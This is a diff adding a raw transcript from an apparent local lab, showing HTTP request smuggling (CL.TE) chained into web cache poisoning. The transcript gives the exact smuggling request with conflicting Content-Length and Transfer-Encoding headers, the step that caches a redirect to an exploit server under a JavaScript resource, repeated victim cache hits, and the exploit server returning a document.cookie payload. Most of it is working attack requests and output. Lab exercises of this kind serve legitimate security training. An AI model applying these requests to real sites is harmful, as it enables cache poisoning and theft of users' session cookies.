@@ -1,0 +1,43 @@
+HTTP request smuggling (CL.TE) -> web cache poisoning — raw transcript (local lab)
+
+  frontend :3300  (CL-only proxy + URL-keyed cache)   -> backend :3001 (TE-aware)
+  exploit server: http://127.0.0.1:8893/post  (text/javascript: alert(document.cookie))
+
+--- STEP 1: DETECTION — smuggle a GET /post/next whose Host we control ---
+POST / HTTP/1.1
+Host: academy.lvh.me:3300
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 158          <- front-end frames by CL
+Transfer-Encoding: chunked   <- back-end frames by TE (front-end ignores this)
+
+0
+
+GET /post/next?postId=3 HTTP/1.1
+Host: anything
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 10
+
+x=1
+
+=> back-end dechunks at "0", the remainder stays buffered on the SAME keep-alive
+   connection and is executed as the NEXT request.
+
+then:  GET / (clean)
+=> 302 Found   Location: http://anything/post?postId=4     (race-y: repeat if 200)
+
+--- STEP 2: POISON — same attack, Host = exploit server ---
+POST / (same framing, Host: 127.0.0.1:8893 smuggled)
+=> 404 (the POST itself is irrelevant — the smuggled GET is what matters)
+
+then:  GET /resources/js/tracking.js   (clean, no headers)
+=> 302 Found   Location: http://127.0.0.1:8893/post?postId=4   X-Cache: miss
+   ^ the front-end misassociates the smuggled request's 302 with THIS request
+     and stores it under /resources/js/tracking.js
+
+--- STEP 3: VICTIM visits — every clean request gets the poisoned redirect ---
+repeat GET /resources/js/tracking.js  x4
+=> 302 Found   Location: http://127.0.0.1:8893/post?postId=4   X-Cache: hit   (4/4)
+
+--- STEP 4: EXPLOIT SERVER ---
+GET http://127.0.0.1:8893/post
+=> 200  Content-Type: text/javascript   body: alert(document.cookie)
